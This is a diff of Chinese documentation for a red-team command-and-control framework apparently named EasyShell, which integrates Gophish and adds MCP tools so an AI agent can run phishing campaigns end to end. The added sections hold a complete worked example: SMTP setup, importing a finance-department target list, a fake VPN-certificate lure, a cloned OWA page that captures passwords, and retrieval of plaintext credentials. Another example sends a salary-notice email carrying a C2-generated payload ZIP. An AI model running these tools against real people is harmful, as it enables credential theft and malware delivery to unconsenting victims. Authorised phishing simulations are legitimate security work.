@@ -109,6 +109,10 @@ Authorization2: Bearer <JWT>
 | `/api/import/site` | 克隆站点为落地页 |
 
 > **注意：** Gophish 原生 API Key 头会被剥离；勿尝试绕过代理直连 Admin 端口。
+>
+> **载荷加密：** `gophish/` 前缀在 `middleware/api_crypto.go` 的 `shouldSkipAPICrypto` 里被跳过，
+> 请求体和响应都是**明文 JSON**，只靠 `Authorization2: Bearer <JWT>` 认证。MCP 侧对应
+> `skip_encrypt=True`，不要套 AES 信封，否则 handler 收到加密信封会当成空结构体。
 
 ### 2.3 载荷附件 API
 
@@ -138,6 +142,48 @@ Content-Type: application/json（加密载荷）
 `payloadType`：`stageless` | `stage_pe`。多架构时每个 `architectures[]` 可单独指定 `listener`。
 
 返回 Gophish 附件字段：`{ content: base64, type, name }`，可直接写入模板 `attachments`。
+
+### 2.4 MCP 工具（钓鱼全套，14 个）
+
+MCP 侧不需要开 Web Hub，直接把这些工具当 REST 封装用（内部都走 2.2 的白名单代理）：
+
+| 工具 | 对应接口 | 用途 |
+|------|----------|------|
+| `easyshell_gophish_status()` | GET `/gophish-hub/status` | enabled / ready / 钓鱼监听 |
+| `easyshell_gophish_dashboard()` | GET `/api/campaigns/summary` + 各列表 | 总览：发送/打开/点击/提交 + 资源计数 |
+| `easyshell_gophish_list(resource, id=0)` | GET `/api/{resource}/`、`/api/{resource}/{id}` | 列资源或取单个详情（含 targets/attachments 全量） |
+| `easyshell_gophish_create(resource, payload)` | POST `/api/{resource}/` | 建 SMTP / 组 / 模板 / 落地页 / 活动 |
+| `easyshell_gophish_update(resource, id, payload)` | PUT `/api/{resource}/{id}` | 改资源（body 带完整对象） |
+| `easyshell_gophish_delete(resource, id)` | DELETE `/api/{resource}/{id}` | 删单个 |
+| `easyshell_gophish_batch_delete(resource, ids)` | POST `/api/{resource}/batch_delete` | 批量删（`"1,2,3"`） |
+| `easyshell_gophish_campaign_results(id, show_submissions=True)` | GET `/api/campaigns/{id}/results` + `/summary` | 结果、状态分布、捕获的凭据 |
+| `easyshell_gophish_campaign_control(action, id)` | POST `…/complete`、`…/results/retry_failed` | 归档 / 重投失败收件人 |
+| `easyshell_gophish_send_test_email(smtp_id, email, template_id=0, url="")` | POST `/api/util/send_test_email` | 发测试邮件（自动取 SMTP 与模板对象） |
+| `easyshell_gophish_import_group(csv_text, group_name="")` | POST `/api/import/group` | 解析 CSV，给名字就直接建组 |
+| `easyshell_gophish_import_site(url)` | POST `/api/import/site` | 克隆站点 HTML 当落地页素材 |
+| `easyshell_gophish_import_email(eml_text, convert_links=False)` | POST `/api/import/email` | EML → 模板字段（≤20MB） |
+| `easyshell_gophish_build_attachment(...)` | POST `/gophish-hub/build-attachment` | 生成载荷 ZIP 附件 |
+
+`resource` 取值：`smtp` | `groups` | `templates` | `pages` | `campaigns`（单数别名也可）。
+集合路径必须带尾斜杠，工具内部已处理。
+
+**最小闭环（全 MCP，无 Web UI）：**
+
+```python
+easyshell_gophish_status()                       # enabled/ready 必须都是 true
+easyshell_gophish_create("smtp", '{"name":"Corp","interface_type":"smtp","host":"smtp.example.com:465","username":"u","password":"p","from_address":"it@example.com"}')
+easyshell_gophish_send_test_email(1, "me@example.com")          # 先验证发信
+easyshell_gophish_import_group("First Name,Email\n三,a@example.com", "财务部")
+easyshell_gophish_create("templates", '{"name":"VPN","subject":"证书过期","html":"<a href=\'{{.URL}}\'>续期</a>","text":"..."}')
+easyshell_gophish_create("pages", '{"name":"仿 OWA","html":"<form ...>","capture_credentials":true,"capture_passwords":true}')
+easyshell_gophish_create("campaigns", json.dumps({
+    "name": "2026Q4 演练", "url": "https://phish.example.com",
+    "template": {"name": "VPN"}, "page": {"name": "仿 OWA"},
+    "smtp": {"name": "Corp"}, "groups": [{"name": "财务部"}], "send_rate": 30,
+}, ensure_ascii=False))
+easyshell_gophish_campaign_results(1)            # 打开/点击/提交 + 明文凭据
+easyshell_gophish_campaign_control("complete", 1)
+```
 
 ---
 
@@ -205,11 +251,24 @@ easyshell_gophish_build_attachment(
 )
 ```
 
+生成后把 ZIP 的 base64 塞进模板 `attachments`，或直接在 Web 模板编辑器一键插入：
+
+```python
+easyshell_gophish_create("templates", json.dumps({
+    "name": "薪资调整通知",
+    "subject": "请查收 2026Q4 薪资调整明细",
+    "html": "<p>详见附件。</p>",
+    "text": "详见附件。",
+    "attachments": [{"name": "薪资明细.zip", "type": "application/zip", "content": "<base64>"}],
+}, ensure_ascii=False))
+```
+
 ### 3.4 落地页
 
-- HTML 编辑或 **导入站点**（`/api/import/site`）克隆目标页。
+- HTML 编辑或 **导入站点**（`/api/import/site`，MCP：`easyshell_gophish_import_site`）克隆目标页。
 - 开启「捕获提交数据」后，form 提交指向钓鱼服务，凭据写入活动 timeline。
 - 预览时注意 `{{.URL}}` 替换行为。
+- EML 现成邮件用 `easyshell_gophish_import_email` 转成模板字段再落库。
 
 ### 3.5 创建活动
 
@@ -239,12 +298,15 @@ easyshell_gophish_build_attachment(
 | Submitted Data | 落地页表单提交 |
 | Email Reported | 用户举报模拟钓鱼 |
 
-Dashboard：`GET /gophish/api/campaigns/summary`  
-单活动：`GET /gophish/api/campaigns/{id}/results`、`/summary`
+Dashboard：`GET /gophish/api/campaigns/summary`（MCP：`easyshell_gophish_dashboard`）  
+单活动：`GET /gophish/api/campaigns/{id}/results`、`/summary`（MCP：`easyshell_gophish_campaign_results`）
 
 ### 4.2 捕获凭据
 
 Timeline 中 `message: "Submitted Data"` 的 `details` 为 JSON payload。前端过滤 `rid` / `recipient` 等内部字段，展示 username/password 等。
+
+MCP 里 `easyshell_gophish_campaign_results(id)` 直接展开：统计 + 收件人状态分布 + 每条提交的字段
+（已剔除 `__original_url`）。要原始 JSON 就走 `easyshell_gophish_list("campaigns", id)`。
 
 可导出 CSV：`活动结果_捕获凭据.csv`（Web 活动结果页）。
 
@@ -267,8 +329,10 @@ Timeline 中 `message: "Submitted Data"` 的 `details` 为 JSON payload。前端
 | 现象 | 排查 |
 |------|------|
 | 顶栏无「邮件钓鱼」 | `gophish_enabled` 是否为 `true` |
-| API 404 模块未启用 | 同上；重启 TeamServer |
+| API 404 模块未启用 | 同上；重启 TeamServer。MCP 报 `邮件钓鱼模块未启用` 也是这个原因 |
 | API 403 禁止访问 | 路径不在白名单；检查是否误调 `/api/users` 等 |
+| MCP 报 `连接失败` | TeamServer 没起，或 `EASHELL_URL` 端口不对（默认 58090） |
+| MCP 建活动报 `Template does not exist` | campaign 用 **name** 引用 template/page/smtp/groups，不是 id |
 | 邮件发不出 | SMTP 凭据、TLS、发件人域名 SPF |
 | 点击链接 404 | 钓鱼 URL 与 `phish_listen` 不一致；防火墙未放行 |
 | 附件无回连 | 监听器未开启；载荷架构与目标 OS 不匹配；AV 查杀 |
